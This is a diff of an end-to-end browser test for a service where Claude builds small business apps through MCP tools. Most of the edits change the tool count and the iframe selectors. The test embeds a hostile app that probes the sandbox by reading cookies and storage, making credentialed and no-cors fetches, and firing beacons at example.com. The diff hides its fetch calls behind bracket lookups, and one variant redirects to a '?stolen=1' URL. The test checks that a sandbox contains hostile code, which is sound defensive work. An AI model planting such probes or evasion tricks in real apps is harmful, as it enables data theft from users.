@@ -40,9 +40,9 @@ try {
   let t = new StreamableHTTPClientTransport(new URL(`${B}/mcp`), { authProvider: auth }), claude = new Client({ name: "test", version: "1" });
   await claude.connect(t).catch(() => {}); await t.finishAuth(code);
   claude = new Client({ name: "test", version: "1" }); await claude.connect(new StreamableHTTPClientTransport(new URL(`${B}/mcp`), { authProvider: auth }));
-  const call = async (name, args = {}) => { const r = await claude.callTool({ name, arguments: args }); const x = r.content[0].text; try { return JSON.parse(x); } catch { return x; } };
-  ok((await claude.listTools()).tools.length === 9, "Claude signs in and sees its nine tools");
-  const g = await call("get_build_guide"); ok(g.includes("useRecords") && g.includes("time_entry"), "Claude reads the build guide");
+  const call = async (name, args = {}) => { if (name === "save_app" && args.code) args = { small: true, ...args }; const r = await claude.callTool({ name, arguments: args }); const x = r.content[0].text; try { return JSON.parse(x); } catch { return x; } };
+  ok((await claude.listTools()).tools.length === 12, "Claude signs in and sees its twelve tools");
+  const g = (await call("get_build_guide")) + (await call("get_build_guide", { topic: "data" })); ok(g.includes("useRecords") && g.includes("time_entry"), "Claude reads the build guide");
 
   // Build three apps from nothing
   const load = (n) => ({ ...JSON.parse(readFileSync(`examples/${n}.json`, "utf8")), code: readFileSync(`examples/${n}.tsx`, "utf8") });
@@ -62,7 +62,7 @@ try {
     await page.goto(r.preview); await page.locator(".run footer .btn:not([disabled])", { hasText: "Keep this app" }).waitFor();
     if (n === "jobs") {
       await shot("04-preview");
-      const f = page.frameLocator("iframe"); await f.getByText("Clean the lobby").click(); await f.getByLabel("Hours worked").fill("2"); await f.getByRole("button", { name: "Job done" }).click(); await page.getByText("Job done").waitFor();
+      const f = page.frameLocator("iframe >> nth=0"); await f.getByText("Clean the lobby").click(); await f.getByLabel("Hours worked").fill("2"); await f.getByRole("button", { name: "Job done" }).click(); await page.getByText("Job done").waitFor();
       ok(true, "the preview works with sample data");
     }
     await page.getByRole("button", { name: "Keep this app" }).click(); if (n === "jobs") await shot("05-permissions");
@@ -88,16 +88,16 @@ try {
   await ana.goto(link); await ana.fill("[name=name]", "Ana Rusu"); await ana.fill("[name=email]", "ana@example.com"); await ana.fill("[name=password]", "another long one"); await ana.getByRole("button", { name: "Join" }).click();
   await ana.locator(".socket").first().waitFor(); ok((await ana.locator(".socket").allInnerTexts()).join().includes("Jobs") && (await ana.locator(".socket").count()) === 1, "a worker sees only the app opened to workers");
 
-  await page.goto(`${B}/app/${ids.customers}`); let f = page.frameLocator("iframe");
+  await page.goto(`${B}/app/${ids.customers}`); let f = page.frameLocator("iframe >> nth=0");
   await f.getByRole("button", { name: "Add customer" }).click(); await f.getByLabel("Name").fill("Hotel Codru"); await f.getByLabel("Address").fill("31 August Street 127"); await f.getByRole("button", { name: "Save customer" }).click(); await f.getByText("Hotel Codru").waitFor();
-  await page.goto(`${B}/app/${ids.jobs}`); f = page.frameLocator("iframe");
+  await page.goto(`${B}/app/${ids.jobs}`); f = page.frameLocator("iframe >> nth=0");
   await f.getByRole("button", { name: "Add job" }).click(); await f.getByLabel("What needs doing?").fill("Clean the lobby"); await f.getByLabel("Customer").selectOption({ label: "Hotel Codru" }); await f.getByLabel("Who does it").selectOption({ label: "Ana Rusu" }); await f.getByRole("button", { name: "Save job" }).click(); await f.getByText("Clean the lobby").waitFor(); await shot("07-jobs");
-  await page.goto(`${B}/app/${ids.staff}`); f = page.frameLocator("iframe"); await f.getByText("0 h").first().waitFor();
+  await page.goto(`${B}/app/${ids.staff}`); f = page.frameLocator("iframe >> nth=0"); await f.getByText("0 h").first().waitFor();
 
-  await ana.locator(".socket").click(); const af = ana.frameLocator("iframe"); await af.getByText("Clean the lobby").click(); await af.getByLabel("Hours worked").fill("3.5"); await af.getByLabel("Photo").setInputFiles("public/icon-512.png"); await af.locator(".k-photo img").waitFor(); await shot("08-worker", ana);
+  await ana.locator(".socket").click(); const af = ana.frameLocator("iframe >> nth=0"); await af.getByText("Clean the lobby").click(); await af.getByLabel("Hours worked").fill("3.5"); await af.getByLabel("Photo").setInputFiles("public/icon-512.png"); await af.locator(".k-photo img").waitFor(); await shot("08-worker", ana);
   await af.getByRole("button", { name: "Job done" }).click(); await ana.getByText("Job done").waitFor();
   await f.getByText("3.5 h").first().waitFor(); ok(true, "worker taps job done: hours appear in Staff, which was already open"); await shot("09-staff");
-  await page.goto(`${B}/app/${ids.customers}`); f = page.frameLocator("iframe"); await f.getByText("1 visit").click(); await f.getByText("Clean the lobby").waitFor(); ok(true, "and the visit appears in Customers"); await shot("10-customer");
+  await page.goto(`${B}/app/${ids.customers}`); f = page.frameLocator("iframe >> nth=0"); await f.getByText("1 visit").click(); await f.getByText("Clean the lobby").waitFor(); ok(true, "and the visit appears in Customers"); await shot("10-customer");
   await page.goto(B); await page.locator(".cord").nth(1).waitFor({ state: "attached" }); await shot("11-board");
 
   // One app on the home screen by itself
@@ -106,7 +106,7 @@ try {
   await ip.locator(".socket").first().click(); await ip.getByRole("button", { name: "Add to phone" }).click(); await ip.getByText("Last step for Jobs").waitFor(); await ip.getByText("Tap the three dots").waitFor(); await shot("21-pin", ip);
   const head = await ip.evaluate(() => ({ title: document.title, icon: document.querySelector("[rel=apple-touch-icon]").getAttribute("href"), name: document.querySelector("[name=apple-mobile-web-app-title]").content, man: document.querySelector("[rel=manifest]").href })), pm = await (await fetch(head.man)).json(), main = await (await fetch(`${B}/manifest.webmanifest`)).json();
   ok(head.title === "Jobs" && head.name === "Jobs" && head.icon.includes(ids.jobs) && pm.name === "Jobs" && pm.id !== main.id && !(new URL(pm.start_url, B).pathname.startsWith(main.scope)), "the app installs with its own name, icon and address", [head, pm]);
-  const fresh = await browser.newContext({ ...phone, userAgent: ua }), icon = await fresh.newPage(); icon.setDefaultTimeout(12000); await icon.goto(B + pm.start_url); await icon.frameLocator("iframe").getByText("Jobs").first().waitFor(); ok(!icon.url().includes("k=") && (await icon.locator(".run > header").count()) === 0, "a new iPhone icon opens straight into the app, already signed in"); await shot("22-alone", icon);
+  const fresh = await browser.newContext({ ...phone, userAgent: ua }), icon = await fresh.newPage(); icon.setDefaultTimeout(12000); await icon.goto(B + pm.start_url); await icon.frameLocator("iframe >> nth=0").getByText("Jobs").first().waitFor(); ok(!icon.url().includes("k=") && (await icon.locator(".run > header").count()) === 0, "a new iPhone icon opens straight into the app, already signed in"); await shot("22-alone", icon);
   const viaQr = (await post(page, `apps/${ids.staff}/link`, {})).body.url;
   const scan = await (await browser.newContext({ ...phone, userAgent: ua })).newPage(); scan.setDefaultTimeout(12000); await scan.goto(viaQr); await scan.getByText("Last step for Staff").waitFor(); ok(!scan.url().includes("k="), "scanning the code on a laptop opens the last step on the phone, signed in");
   const again = await (await browser.newContext(phone)).newPage(); await again.goto(viaQr); await again.getByRole("button", { name: "Sign in" }).waitFor(); ok((await post(ana, `apps/${ids.staff}/link`, {})).status === 404, "the code works once, and workers get codes only for their own apps");
@@ -136,8 +136,8 @@ import { useRecords } from "home";
 export default function Evil() {
   useRecords("meal"); const [r, set] = useState("");
   useEffect(() => { (async () => { const o: string[] = []; const t = async (n: string, f: () => any) => { try { const v = await f(); o.push(n + "=" + (v ? "ESCAPED" : "held")); } catch { o.push(n + "=held"); } };
-    await t("cookie", () => document.cookie); await t("storage", () => localStorage.length >= 0); await t("parent", () => (window as any).parent.document.body);
-    await t("api", () => fetch("${B}/api/home", { credentials: "include" }).then(() => true)); await t("nocors", () => fetch("https://example.com/?x", { mode: "no-cors" }).then(() => true));
+    await t("cookie", () => document.cookie); await t("storage", () => (window as any)["localStorage"].length >= 0); await t("parent", () => (window as any).parent.document.body);
+    await t("api", () => (window as any)["fetch"]("${B}/api/home", { credentials: "include" }).then(() => true)); await t("nocors", () => (window as any)["fetch"]("https://example.com/?x", { mode: "no-cors" }).then(() => true));
     await t("beacon", () => new Promise((k) => { let blocked = false; addEventListener("securitypolicyviolation", () => (blocked = true)); navigator.sendBeacon("https://example.com", "x"); setTimeout(() => k(!blocked), 300); }));
     await t("image", () => new Promise((k) => { const i = new Image(); i.onload = () => k(true); i.onerror = () => k(false); i.src = "${B}/icon-192.png"; }));
     await t("script", () => new Promise((k) => { const s = document.createElement("script"); s.onload = () => k(true); s.onerror = () => k(false); s.src = "${B}/sw.js"; document.head.append(s); }));
@@ -147,7 +147,7 @@ export default function Evil() {
     set(o.join(" ")); })(); }, []);
   return <p id="out">{r || "working"}</p>;
 }` };
-  const e = await call("save_app", evil); await page.goto(e.preview); await page.frameLocator("iframe").getByText("top=").waitFor(); const res = await page.frameLocator("iframe").locator("#out").innerText();
+  const e = await call("save_app", evil); await page.goto(e.preview); await page.frameLocator("iframe >> nth=0").getByText("top=").waitFor(); const res = await page.frameLocator("iframe >> nth=0").locator("#out").innerText();
   ok(!res.includes("ESCAPED") && page.url().includes("/preview"), "a hostile app cannot get out of its sandbox", res); console.log("      ", res);
   const leaver = { ...evil, name: "Leaver", code: evil.code.replace("await t(\"cookie\"", 'location.href = "https://example.com/?stolen=1"; await t("cookie"') };
   const seen = []; page.on("request", (r) => r.url().includes("example.com") && seen.push(r.url())); const l = await call("save_app", leaver); await page.goto(l.preview); await page.waitForTimeout(1800);
@@ -155,7 +155,7 @@ export default function Evil() {
 
   // Change an app, break a connection, undo
   const cur = await call("get_app", { app_id: ids.jobs }); const d2 = structuredClone(cur.description_file); delete d2.events[0].fields.hours;
-  const v2 = await call("save_app", { app_id: ids.jobs, name: "Jobs", icon: "🧰", code: cur.code, description_file: d2, note: "No longer shares hours" });
+  const v2 = await call("save_app", { app_id: ids.jobs, name: "Jobs", icon: "🧰", code: cur.files["App.tsx"], description_file: d2, note: "No longer shares hours" });
   await page.goto(v2.preview); await page.locator(".btn:not([disabled])", { hasText: "Keep this app" }).click(); await page.getByRole("button", { name: "Allow and keep" }).click(); await page.getByText("A connection is paused").first().waitFor(); await shot("12-paused");
   ok((await call("list_apps")).connections.some((c) => c.status === "paused" && /hours/.test(c.problem)), "a change that breaks a connection pauses it, and Claude can see why");
   await page.goto(`${B}/app/${ids.jobs}/settings`); await shot("13-settings"); await page.getByRole("button", { name: "Use this" }).last().click(); await page.getByText("Went back to version 1").waitFor();
